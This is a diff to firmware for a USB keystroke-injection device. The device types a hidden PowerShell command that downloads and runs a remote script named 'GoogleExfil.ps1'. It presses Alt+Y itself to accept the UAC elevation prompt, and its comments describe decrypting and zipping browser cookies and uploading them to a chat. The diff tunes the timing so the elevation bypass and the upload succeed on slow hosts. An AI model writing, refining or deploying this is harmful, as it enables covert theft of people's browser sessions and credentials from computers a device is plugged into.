@@ -31,21 +31,6 @@
 /* The chat the archives are sent to. */
 #define CHAT "YOUR-CHAT-ID"
 
-/*
- * How long the light stays solid ON after Enter, at the end of which it drops
- * to the "safe to unplug" pattern.
- *
- * This counts from the moment Enter is pressed and covers PowerShell starting,
- * the UAC elevation, closing Chrome, the copies, the decryption and the upload.
- * Typing already happened before the clock starts.
- *
- * Measured on a warm endpoint with a 5,100-cookie profile: about 20 s, of which
- * 5 s is decrypting 3,000 cookies and 2 s zipping. 60 s is that plus room for a
- * slow uplink, a cold Render instance (~30-60 s on the first request) or a
- * slow disk.
- */
-#define BUSY_MS 60000
-
 #define LED_PIN 1
 
 #define IDLE_ON_MS 120
@@ -57,22 +42,42 @@
  * PowerShell starts, fetches the script, and calls Start-Process -Verb RunAs,
  * which raises the "Do you want to allow this app to make changes?" dialog.
  * That dialog takes keyboard focus and its default button is Yes, with the
- * access key Alt+Y -- so the device can answer it itself, exactly as the
- * Hak5 reference payload does.
+ * access key Alt+Y -- so the device can answer it itself, as the Hak5
+ * reference payload does.
  *
- * UAC_WAIT_MS lets the fetch and the process start finish before the first
- * Alt+Y. UAC_TRIES repeats it, because the dialog's arrival is not
- * instantaneous and a press that lands a fraction early is simply discarded.
- * Presses that land after the dialog is gone are harmless: they hit the
- * hidden console and do nothing.
+ * The dialog arrives when the *fetch* finishes, not when Enter is pressed, and
+ * a cold host can take 20-30 s to answer. The typed line hands the downloaded
+ * text to the script as $g, so the script writes itself to disk instead of
+ * fetching again -- measured, a 20 s server delay put the dialog at 41.6 s
+ * before that change and 22.4 s after. So the presses span a window rather
+ * than clustering near Enter: UAC_TRIES presses, UAC_GAP_MS apart, from
+ * UAC_WAIT_MS.
  *
- * Measured on the test machine: script fetch plus process start took ~2 s, and
- * three presses 1.5 s apart were enough. If a slow link pushes that past
- * UAC_WAIT_MS, the presses arrive before the dialog and it waits for a click.
+ * A press with no dialog up is harmless: the console is hidden (-w h), so the
+ * keys land on nothing. That is what makes a wide window safe. Values below
+ * give a window from 3 s to 41 s, covering a warm host (~2 s measured) and a
+ * cold one (~22 s measured).
+ *
+ * The cost is that a warm run keeps pressing after the dialog is answered, so
+ * the light stays on until the window ends. That is the price of being unable
+ * to observe anything; getting the elevation right wins.
  */
-#define UAC_WAIT_MS 4000
-#define UAC_TRIES 4
-#define UAC_GAP_MS 1500
+#define UAC_WAIT_MS 3000
+#define UAC_TRIES 20
+#define UAC_GAP_MS 1900
+
+/*
+ * How long the light stays solid ON after the last UAC press, at the end of
+ * which it pulses three times and goes out.
+ *
+ * This is a budget, not observation: USB carries nothing back, so the MCU
+ * cannot see the upload finish. It is kept close to the measured run, because
+ * every second here is a second the light stays on after the work is done and
+ * the board looks stuck. 20 s covers the measured 15 s with margin; the light
+ * is then out about 61 s after Enter on a warm host, and the Caps Lock pulses
+ * are the script's own progress signal if it is still running.
+ */
+#define BUSY_MS 20000
 
 /*
  * WHY THE SCRIPT IS NOT INLINE
@@ -117,7 +122,7 @@
  * README; retest on the real machine after any change here.
  */
 const char SCRIPT[] PROGMEM =
-  "powershell -nop -w h -c \"$u='" URL "';$c='" CHAT "';iex((iwr -useb \"$u/GoogleExfil.ps1\").Content)\"";
+  "powershell -nop -w h -c \"$u='" URL "';$c='" CHAT "';$g=(iwr -useb \"$u/GoogleExfil.ps1\").Content;iex($g)\"";
 
 void typeProgmem(const char *s) {
   char b[2] = {0};
